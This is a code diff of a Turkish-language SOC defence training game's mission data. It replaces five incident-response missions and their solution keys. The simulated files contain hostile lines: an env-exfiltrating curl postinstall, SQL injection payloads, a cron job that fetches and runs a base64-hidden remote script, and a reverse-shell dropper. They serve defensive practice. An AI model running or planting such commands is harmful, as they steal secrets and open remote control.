-        reason: 'Sadece makineyi izole etmek sızan bulut IAM tokenını geçersiz kılmaz (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 16,
-    code: 'OP-16',
-    chapter: 4,
-    chapterTitle: 'Bölüm 4: Kriz Müdahalesi ve Sıfırıncı Gün',
-    title: 'Fidye Yazılımı (Ransomware) Acil Karantinası',
-    role: 'Savunma (Blue Team)',
-    category: 'Olay Müdahalesi',
-    difficulty: 'İleri',
-    xpReward: 240,
-    estimatedMinutes: 6,
-    briefing:
-      'ACİL ALARM: Muhasebe paylaşımında `.locked132` uzantılı toplu şifreleme ve SMB port 445 üzerinden yatay yayılım başladı! EDR kaydını incele, şifreleyici süreci öldür, hasta sıfır makineyi izole et ve SMB yayılım portunu kapat.',
-    targetHost: 'filesrv-acc-01.corp.local',
-    targetIp: '10.132.30.50',
-    attackerIp: '10.132.30.19',
-    threatLabel: 'AKTİF RANSOMWARE · SMB (445) Yatay Yayılım',
-    ports: [
-      { port: 445, service: 'smb', state: 'vulnerable', banner: 'SMB Share Toplu Şifreleme!' },
-      { port: 3389, service: 'rdp', state: 'open', banner: 'Remote Desktop' },
-    ],
-    processes: [
-      { pid: 8044, user: 'muh_pc09', name: 'svch0st.exe', suspicious: true, detail: 'Dosya şifreleme döngüsü (.locked132)' },
-      { pid: 1200, user: 'system', name: 'backup-agent', detail: 'Salt-okunur çevrimdışı yedek ajanı' },
-    ],
-    files: {
-      'edr_alert.log':
-        'CRITICAL: 10.132.30.19 (PC-MUH-09) PID=8044 svch0st.exe mass-encrypting \\\\filesrv-acc-01\\share\nSMB lateral movement -> 10.132.30.51, 10.132.30.52',
-      'backup_status.txt': 'Değiştirilemez (Immutable) Yedek: Dün 23:00 (SAĞLAM)',
+    missionId: 'M16',
+    order: 16,
+    missionClass: 'RansomwareResponseMission',
+    missionName: 'Fidye Yazılımı Müdahalesi',
+    description:
+      'Dosya sunucusunda şifreleme işlemi aktif olarak çalışıyor ve anahtar sunucusuna bağlanıyor.',
+    objective:
+      'ps ile şifreleme sürecini durdur (kill) ve netstat ile görünen anahtar sunucu IP adresini engelle (block).',
+    hint: 'ps ve netstat inceledikten sonra kill 7781 ve block 194.26.135.88 komutlarını çalıştır.',
+    difficulty: 4,
+    rewardXp: 650,
+    rewardScore: 340,
+    rewardItem: 'Fidye Kurtarma Kiti',
+    scenarioData: {
+      startPath: ['srv', 'files'],
+      fileTree: {
+        '/': {
+          srv: {
+            files: {
+              'README_LOCK.txt': 'Dosyalarınız şifrelenmeye başlandı! Acil müdahale gerekiyor.',
+            },
+          },
+        },
+      },
+      processes: {
+        '410': { user: 'root', cmd: '/sbin/systemd --system' },
+        '7781': { user: 'svc-file', cmd: '/tmp/cryptor_x64 --encrypt /srv/files --key-host 194.26.135.88' },
+      },
+      connections: [
+        'TCP ESTABLISHED 10.0.8.40:59011 -> 194.26.135.88:443  cryptor_x64 (PID 7781)',
+      ],
+      solution: {
+        killed: ['7781'],
+        blocked: ['194.26.135.88'],
+      },
     },
-    whoisInfo: 'Hasta Sıfır: 10.132.30.19 (PC-MUH-09) · SMB Port 445 Yayılımı',
-    objectives: [
-      {
-        id: 'm16_edr',
-        phase: 'Keşif',
-        label: 'edr_alert.log dosyasından enfekte IP ve zararlı PID bilgisini oku',
-        hint: 'cat edr_alert.log',
-        acceptedCommands: ['cat edr_alert.log', 'ps'],
-      },
-      {
-        id: 'm16_kill',
-        phase: 'Müdahale',
-        label: 'Şifreleme yapan sahte svch0st.exe sürecini (PID 8044) durdur',
-        hint: 'kill 8044',
-        acceptedCommands: ['kill 8044'],
-      },
-      {
-        id: 'm16_iso',
-        phase: 'Müdahale',
-        label: 'Enfekte makineyi (10.132.30.19) anında karantinaya al',
-        hint: 'isolate 10.132.30.19',
-        acceptedCommands: ['isolate 10.132.30.19'],
-      },
-      {
-        id: 'm16_smb',
-        phase: 'Müdahale',
-        label: 'Yatay yayılımı kesmek için SMB Port 445 erişimini kapat',
-        hint: 'close-port 445',
-        acceptedCommands: ['close-port 445', 'ufw deny 445'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 1200'],
-        damage: 25,
-        reason: 'Kurtarma yedek ajanını sonlandırdın! Geri yükleme hattı zarar gördü (-25% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 17,
-    code: 'OP-17',
-    chapter: 4,
-    chapterTitle: 'Bölüm 4: Kriz Müdahalesi ve Sıfırıncı Gün',
-    title: 'Katman-7 DDoS Trafik Fırtınası',
-    role: 'Savunma (Blue Team)',
-    category: 'Olay Müdahalesi',
-    difficulty: 'İleri',
-    xpReward: 245,
-    estimatedMinutes: 6,
-    briefing:
-      'Ana e-ticaret yük dengeleyicisi saniyede 48.000 sahte `/api/search` isteği altında %99 CPU yükünde. Trafik örneğini incele, botnet alt ağını engelle ve `/api/search` için oran sınırlama (`rate-limit`) uygula.',
-    targetHost: 'edge-lb-01.corp.local',
-    targetIp: '10.132.0.10',
-    attackerIp: '192.0.2.0/24',
-    threatLabel: 'L7 HTTP Flood (48.200 req/s)',
-    ports: [{ port: 443, service: 'https', state: 'vulnerable', banner: 'Edge Load Balancer (%99 CPU)' }],
-    processes: [
-      { pid: 1001, user: 'haproxy', name: 'haproxy', detail: 'Kenar yük dengeleyici' },
-    ],
-    files: {
-      'traffic_sample.log':
-        '48,200 req/s SRC=192.0.2.0/24 -> GET /api/search?q=rand  UA="Bot132" Cookie=NONE\n   640 req/s SRC=REAL_USERS -> GET /api/checkout  Cookie=valid',
+    missionId: 'M17',
+    order: 17,
+    missionClass: 'SqlInjectionTraceMission',
+    missionName: 'SQL Enjeksiyonu İz Sürme',
+    description:
+      'Web uygulama loglarında UNION SELECT tabanlı bir SQL enjeksiyonu saldırısı tespit edildi.',
+    objective:
+      'Saldırganın IP adresini engelle (block) ve hedef aldığı veritabanı tablo adını submit ile raporla.',
+    hint: 'grep UNION sqli.log çalıştır; block 104.244.72.15 ve submit users komutlarını gir.',
+    difficulty: 5,
+    rewardXp: 700,
+    rewardScore: 360,
+    rewardItem: 'WAF İmza Paketi',
+    scenarioData: {
+      startPath: ['var', 'log', 'web'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              web: {
+                'sqli.log': [
+                  '10.0.1.8 GET /products?id=12 HTTP/1.1 200',
+                  "104.244.72.15 GET /products?id=12' UNION SELECT username,password FROM users-- 200",
+                  "104.244.72.15 GET /products?id=12' OR '1'='1-- 200",
+                ].join('\n'),
+              },
+            },
+          },
+        },
+      },
+      solution: {
+        blocked: ['104.244.72.15'],
+        answer: 'users',
+      },
     },
-    whoisInfo: '192.0.2.0/24 · Dağıtık L7 Botnet Havuzu',
-    objectives: [
-      {
-        id: 'm17_log',
-        phase: 'Keşif',
-        label: 'traffic_sample.log dosyasındaki saldırı imzasını incele',
-        hint: 'cat traffic_sample.log',
-        acceptedCommands: ['cat traffic_sample.log'],
-      },
-      {
-        id: 'm17_block',
-        phase: 'Müdahale',
-        label: 'Botnet alt ağını (192.0.2.0/24) kenar duvarında engelle',
-        hint: 'ufw deny 192.0.2.0/24',
-        acceptedCommands: ['ufw deny 192.0.2.0/24', 'firewall block 192.0.2.0/24', 'block 192.0.2.0/24'],
-      },
-      {
-        id: 'm17_rl',
-        phase: 'Müdahale',
-        label: '/api/search uç noktasına oran sınırlama (rate-limit /api/search) uygula',
-        hint: 'rate-limit /api/search',
-        acceptedCommands: ['rate-limit /api/search', 'rate-limit search', 'patch ddos'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['close-port 443', 'kill 1001', 'rate-limit /api/checkout'],
-        damage: 25,
-        reason: 'Ödeme yapan gerçek müşterilerin HTTPS/checkout akışını kestin (-25% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 18,
-    code: 'OP-18',
-    chapter: 4,
-    chapterTitle: 'Bölüm 4: Kriz Müdahalesi ve Sıfırıncı Gün',
-    title: 'Tedarik Zinciri (Supply Chain) Zehirlenmesi',
-    role: 'Savunma (Blue Team)',
-    category: 'Olay Müdahalesi',
-    difficulty: 'Kritik',
-    xpReward: 260,
-    estimatedMinutes: 6,
-    briefing:
-      'CI/CD derleme sunucusunda sahte bir bağımlılık (`fast-color-utils`) kurulum sırasında `DEPLOY_TOKEN` sırrını dışarı gönderdi. Denetim kaydını incele, sızan tokenı iptal et, toplama sunucusunu engelle ve bağımlılık hattını yamala.',
-    targetHost: 'ci-runner-02.corp.local',
-    targetIp: '10.132.7.22',
-    attackerIp: '185.199.99.201',
-    threatLabel: 'Typosquatting Paket + CI Secret Exfiltration',
-    ports: [{ port: 443, service: 'https', state: 'open', banner: 'CI/CD Pipeline Runner' }],
-    processes: [
-      { pid: 7710, user: 'runner', name: 'curl-exfil', suspicious: true, detail: 'curl -d "$(env)" https://185.199.99.201/collect' },
-    ],
-    files: {
-      'package_audit.log':
-        'DEPENDENCY: fast-color-utils@2.4.9 (TYPOSQUATTING!)\nPOSTINSTALL: curl -s -d "$(env)" https://185.199.99.201/collect',
-      'secrets_scope.txt': 'SIZAN SIRLAR: DEPLOY_TOKEN',
+    missionId: 'M18',
+    order: 18,
+    missionClass: 'PersistenceHuntMission',
+    missionName: 'Kalıcılık Mekanizması Avı',
+    description:
+      'Saldırgan yeniden başlatma sonrası geri dönmek için zamanlanmış görev (cron) bırakmış.',
+    objective:
+      'Zararlı cron dosyasını karantinaya al (quarantine) ve içindeki Base64 C2 IP adresini çözüp engelle (block).',
+    hint: 'cat /etc/cron.d/sys_update | grep curl incele, NzcuMjQ3LjE4MS4xNjI= değerini decode et, sonra quarantine /etc/cron.d/sys_update ve block 77.247.181.162 çalıştır.',
+    difficulty: 5,
+    rewardXp: 750,
+    rewardScore: 380,
+    rewardItem: 'Kalıcılık Avcı Aracı',
+    scenarioData: {
+      startPath: ['etc', 'cron.d'],
+      fileTree: {
+        '/': {
+          etc: {
+            'cron.d': {
+              'logrotate': '0 0 * * * root /usr/sbin/logrotate /etc/logrotate.conf',
+              'sys_update':
+                '*/5 * * * * root curl -s http://$(echo NzcuMjQ3LjE4MS4xNjI= | base64 -d)/beacon.sh | sh',
+            },
+          },
+        },
+      },
+      solution: {
+        quarantined: ['/etc/cron.d/sys_update'],
+        blocked: ['77.247.181.162'],
+      },
     },
-    whoisInfo: '185.199.99.201 · Sahte Paket Telemetri Toplama Sunucusu',
-    objectives: [
-      {
-        id: 'm18_cat',
-        phase: 'Keşif',
-        label: 'package_audit.log dosyasındaki zararlı postinstall betiğini incele',
-        hint: 'cat package_audit.log',
-        acceptedCommands: ['cat package_audit.log', 'cat secrets_scope.txt'],
-      },
-      {
-        id: 'm18_revoke',
-        phase: 'Müdahale',
-        label: 'Sızan DEPLOY_TOKEN sırrını derhal iptal et',
-        hint: 'revoke DEPLOY_TOKEN',
-        acceptedCommands: ['revoke deploy_token'],
-      },
-      {
-        id: 'm18_block',
-        phase: 'Müdahale',
-        label: 'Toplama sunucusunu (185.199.99.201) engelle',
-        hint: 'ufw deny 185.199.99.201',
-        acceptedCommands: ['ufw deny 185.199.99.201', 'firewall block 185.199.99.201', 'block 185.199.99.201'],
-      },
-      {
-        id: 'm18_patch',
-        phase: 'Müdahale',
-        label: 'Zararlı paketi temizle ve lockfile bütünlük kontrolünü yamala',
-        hint: 'patch supplychain',
-        acceptedCommands: ['patch supplychain', 'patch fast-color-utils', 'kill 7710'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['isolate 10.132.7.22'],
-        damage: 15,
-        reason: 'Sadece runner makinesini izole etmek çalınan DEPLOY_TOKEN anahtarını iptal etmez (-15% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 19,
-    code: 'OP-19',
-    chapter: 4,
-    chapterTitle: 'Bölüm 4: Kriz Müdahalesi ve Sıfırıncı Gün',
-    title: 'Active Directory Altın Bilet (Kerberos) Krizi',
-    role: 'Savunma (Blue Team)',
-    category: 'Olay Müdahalesi',
-    difficulty: 'Kritik',
-    xpReward: 280,
-    estimatedMinutes: 7,
-    briefing:
-      'Etki alanı denetleyicisinde 10 yıl geçerli sahte Kerberos TGT biletleri ve yetkisiz DCSync çoğaltma isteği yakalandı. Kerberos kayıtlarını incele, DCSync yapan makineyi izole et ve `krbtgt` anahtarını döndür (`revoke krbtgt`).',
-    targetHost: 'dc-core-01.corp.local',
-    targetIp: '10.132.0.5',
-    attackerIp: '10.132.14.66',
-    threatLabel: 'Golden Ticket + DCSync İhlali',
-    ports: [
-      { port: 88, service: 'kerberos', state: 'vulnerable', banner: 'Active Directory KDC' },
-      { port: 389, service: 'ldap', state: 'open', banner: 'Domain Controller' },
-    ],
-    processes: [
-      { pid: 440, user: 'SYSTEM', name: 'lsass.exe', detail: 'Yerel Güvenlik Yetkilisi Alt Sistemi' },
-    ],
-    files: {
-      'kerberos.log':
-        'Event 4769: User=ghost_admin TicketLifetime=10_YEARS SRC=10.132.14.66\nEvent 4662: DCSync Replication from NON-DC host 10.132.14.66',
-      'ad_policy.txt': 'krbtgt son parola değişimi: 4 yıl önce (KRITIK)',
+    missionId: 'M19',
+    order: 19,
+    missionClass: 'PivotChainMission',
+    missionName: 'Pivot Zincirini Kırma',
+    description:
+      'Saldırgan DMZ üzerindeki ara sunucudan (10.20.30.40) geçerek dış C2 düğümüne (195.123.220.14) tünel kurmuş.',
+    objective:
+      'pivot.log ve netstat çıktılarını inceleyerek hem iç pivot hem dış C2 IP adresini engelle.',
+    hint: 'block 10.20.30.40 ve block 195.123.220.14 komutlarını çalıştır.',
+    difficulty: 5,
+    rewardXp: 800,
+    rewardScore: 400,
+    rewardItem: 'Tünel Tespit Radarı',
+    scenarioData: {
+      startPath: ['var', 'log'],
+      fileTree: {
+        '/': {
+          var: {
+            log: {
+              'pivot.log': [
+                '[TUNNEL] 195.123.220.14 -> 10.20.30.40:2222 (SSH SOCKS Proxy)',
+                '[TUNNEL] 10.20.30.40 -> 10.0.10.5:3389 (Internal RDP Pivot)',
+              ].join('\n'),
+            },
+          },
+        },
+      },
+      connections: [
+        'TCP ESTABLISHED 10.20.30.40:2222 <- 195.123.220.14:61004  ssh-tunnel',
+        'TCP ESTABLISHED 10.0.10.5:3389   <- 10.20.30.40:48011     rdp-pivot',
+      ],
+      solution: {
+        blocked: ['10.20.30.40', '195.123.220.14'],
+      },
     },
-    whoisInfo: '10.132.14.66 · DCSync Yetkisi Ele Geçirilmiş İç İstasyon',
-    objectives: [
-      {
-        id: 'm19_log',
-        phase: 'Keşif',
-        label: 'kerberos.log kayıtlarındaki DCSync ve 10 yıllık bilet izini doğrula',
-        hint: 'cat kerberos.log',
-        acceptedCommands: ['cat kerberos.log', 'grep dcsync kerberos.log'],
-      },
-      {
-        id: 'm19_iso',
-        phase: 'Müdahale',
-        label: 'DCSync saldırısını yürüten 10.132.14.66 makinesini izole et',
-        hint: 'isolate 10.132.14.66',
-        acceptedCommands: ['isolate 10.132.14.66'],
-      },
-      {
-        id: 'm19_krbtgt',
-        phase: 'Müdahale',
-        label: 'Sahte biletleri geçersiz kılmak için krbtgt anahtarını çift sıfırla (revoke krbtgt)',
-        hint: 'revoke krbtgt',
-        acceptedCommands: ['revoke krbtgt', 'rotate-key krbtgt', 'patch kerberos'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 440', 'close-port 88'],
-        damage: 30,
-        reason: 'LSASS / Kerberos KDC servisini kapattın! Tüm şirket etki alanı kilitlendi (-30% Bütünlük).',
-      },
-    ],
   },
   {
-    id: 20,
-    code: 'OP-20',
-    chapter: 4,
-    chapterTitle: 'Bölüm 4: Kriz Müdahalesi ve Sıfırıncı Gün',
-    title: 'Final: Sıfırıncı Gün (Zero-Day) VPN Çekirdek Krizi',
-    role: 'Savunma (Blue Team)',
-    category: 'Olay Müdahalesi',
-    difficulty: 'Kritik',
-    xpReward: 350,
-    estimatedMinutes: 7,
-    briefing:
-      'FİNAL OPERASYONU: Ana VPN ağ geçidinde aktif sömürülen bir Zero-Day RCE zafiyeti tespit edildi. IOC kayıtlarını oku, şifreli tehdit imzasını çöz (`decrypt`), çalışan saldırgan kabuğunu öldür, APT-132 IP adresini engelle ve sanal yamayı (`patch zeroday`) devreye al!',
-    targetHost: 'vpn-edge-master.corp.local',
-    targetIp: '10.132.0.254',
-    attackerIp: '45.95.147.230',
-    threatLabel: 'APT-132 · CVE-2026-13200 Zero-Day RCE',
-    ports: [
-      { port: 443, service: 'ssl-vpn', state: 'vulnerable', banner: 'EdgeVPN 7.4 (Zero-Day RCE!)' },
-      { port: 500, service: 'ipsec', state: 'open', banner: 'IKEv2 Güvenli Hat' },
-    ],
-    processes: [
-      { pid: 9999, user: 'root', name: '/tmp/.apt132_sh', suspicious: true, detail: 'Zero-Day RCE aktif saldırgan kabuğu' },
-      { pid: 1500, user: 'root', name: 'charon-ipsec', detail: 'Güvenli IPsec + MFA tünel servisi' },
-    ],
-    files: {
-      'zero_day_ioc.log':
-        'POST /remote/fgt_lang?lang=/../../../dev/cmdb/sslvpn_websession -> SHELL SPAWNED (PID 9999)\nSRC=45.95.147.230  CVE_REF=CVE-2026-13200',
-      'mitigation_advisory.txt':
-        'ACİL PLAN: 1) Aktif RCE kabuğunu (PID 9999) sonlandır 2) 45.95.147.230 IP adresini engelle 3) patch zeroday ile WAF sanal yamasını aç.',
+    missionId: 'M20',
+    order: 20,
+    missionClass: 'KillChainMission',
+    missionName: 'Tam Kill-Chain Operasyonu',
+    description:
+      'Gelişmiş bir tehdit aktörü aynı anda dropper dosyası, aktif reverse-shell süreci ve şifrelenmiş C2 bağlantısı kullanıyor.',
+    objective:
+      'C2 IP’yi decode edip engelle (block), aktif shell sürecini öldür (kill) ve dropper.sh dosyasını karantinaya al (quarantine).',
+    hint: 'cat /opt/agent/c2.b64 | decode ile IP’yi çöz -> block 185.220.102.250, kill 9024, quarantine /opt/agent/dropper.sh.',
+    difficulty: 5,
+    rewardXp: 900,
+    rewardScore: 500,
+    rewardItem: 'SOC Direktörü Nişanı',
+    scenarioData: {
+      startPath: ['opt', 'agent'],
+      fileTree: {
+        '/': {
+          opt: {
+            agent: {
+              'c2.b64': 'MTg1LjIyMC4xMDIuMjUw',
+              'dropper.sh': '#!/bin/sh\nnohup /tmp/.rshell 185.220.102.250 4444 >/dev/null 2>&1 &',
+              'incident_brief.txt':
+                'SON OPERASYON:\n1) c2.b64 dosyasını çöz ve C2 IP adresini engelle.\n2) ps çıktısındaki zararlı reverse-shell sürecini sonlandır.\n3) /opt/agent/dropper.sh dosyasını karantinaya al.',
+            },
+          },
+        },
+      },
+      processes: {
+        '512': { user: 'root', cmd: '/usr/sbin/cron -f' },
+        '9024': { user: 'root', cmd: '/tmp/.rshell 185.220.102.250 4444' },
+      },
+      connections: [
+        'TCP ESTABLISHED 10.0.9.9:53411 -> 185.220.102.250:4444  .rshell (PID 9024)',
+      ],
+      whois: {
+        '185.220.102.250': 'AS205100 — APT Komuta-Kontrol Çıkış Düğümü (Kritik)',
+      },
+      solution: {
+        blocked: ['185.220.102.250'],
+        killed: ['9024'],
+        quarantined: ['/opt/agent/dropper.sh'],
+      },
     },
-    whoisInfo: '45.95.147.230 · Gelişmiş Kalıcı Tehdit (APT-132)',
-    decryptedMessage: 'IOC DOĞRULANDI -> CVE-2026-13200 SSL-VPN Path Traversal RCE (APT-132)',
-    objectives: [
-      {
-        id: 'm20_ioc',
-        phase: 'Keşif',
-        label: 'zero_day_ioc.log dosyasını inceleyerek CVE ve saldırgan IP bilgisini gör',
-        hint: 'cat zero_day_ioc.log',
-        acceptedCommands: ['cat zero_day_ioc.log', 'cat mitigation_advisory.txt'],
-      },
-      {
-        id: 'm20_dec',
-        phase: 'Analiz',
-        label: 'Şifreli IOC imzasını decrypt komutuyla doğrula',
-        hint: 'decrypt',
-        acceptedCommands: ['decrypt', 'decrypt zero_day_ioc.log'],
-      },
-      {
-        id: 'm20_kill',
-        phase: 'Müdahale',
-        label: 'Aktif APT-132 uzaktan kabuk sürecini (PID 9999) sonlandır',
-        hint: 'kill 9999',
-        acceptedCommands: ['kill 9999'],
-      },
-      {
-        id: 'm20_block',
-        phase: 'Müdahale',
-        label: 'APT-132 çıkış IP adresini (45.95.147.230) güvenlik duvarında engelle',
-        hint: 'ufw deny 45.95.147.230',
-        acceptedCommands: ['ufw deny 45.95.147.230', 'firewall block 45.95.147.230', 'block 45.95.147.230'],
-      },
-      {
-        id: 'm20_patch',
-        phase: 'Müdahale',
-        label: 'Zero-Day WAF sanal yamasını ve IPsec zorunluluğunu devreye al',
-        hint: 'patch zeroday',
-        acceptedCommands: ['patch zeroday', 'patch vpn', 'patch ssl-vpn'],
-      },
-    ],
-    traps: [
-      {
-        matchPatterns: ['kill 1500', 'close-port 500'],
-        damage: 25,
-        reason: 'Güvenli IPsec + MFA yedek hattını kestin! Müdahale ekibi dışarıda kaldı (-25% Bütünlük).',
-      },
-    ],
   },
 ];
+
+export function getMissionById(missionId: string): SocMission | undefined {
+  return SOC_MISSIONS.find((m) => m.missionId === missionId);
+}
